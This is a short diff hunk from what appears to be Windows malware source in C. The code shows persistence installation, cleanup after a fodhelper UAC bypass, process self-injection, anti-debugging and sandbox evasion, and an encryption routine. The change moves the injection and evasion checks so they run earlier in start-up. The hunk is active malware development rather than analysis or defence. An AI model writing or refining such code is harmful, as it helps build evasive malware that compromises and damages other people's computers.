@@ -867,6 +867,8 @@ void entry() {
       { WCHAR mk[MAX_PATH]; if (GetTempPathW(MAX_PATH, mk)) { lstrcatW(mk, L"kobx.el"); HANDLE hm = CreateFileW(mk, GENERIC_WRITE, 0, 0, CREATE_ALWAYS, FILE_ATTRIBUTE_NORMAL, 0); if (hm != INVALID_HANDLE_VALUE) CloseHandle(hm); } }
       if (!argz_option(na, av, L"nopersist")) { _mem_initialize(); _install_persistence(); Sleep(1200); _fodhelper_clean(); }
     }
+    if (!_is_injected() && _inject_self()) ExitProcess(0);
+    if (!_is_forced() && (_anti_debug() || _sandbox())) ExitProcess(0);
     { const WCHAR* q = GetCommandLineW();
       while (q && *q) {
         if (q[0]==L'-' && q[1]==L'd' && q[2]==L'e' && q[3]==L'l' && q[4]==L'a' && q[5]==L'y' && q[6]==L'=') {
@@ -878,8 +880,6 @@ void entry() {
         q++;
       }
     }
-    if (!_is_injected() && _inject_self()) ExitProcess(0);
-    if (!_is_forced() && (_anti_debug() || _sandbox())) ExitProcess(0);
     ECRYPT_init();
     _mem_initialize();
 
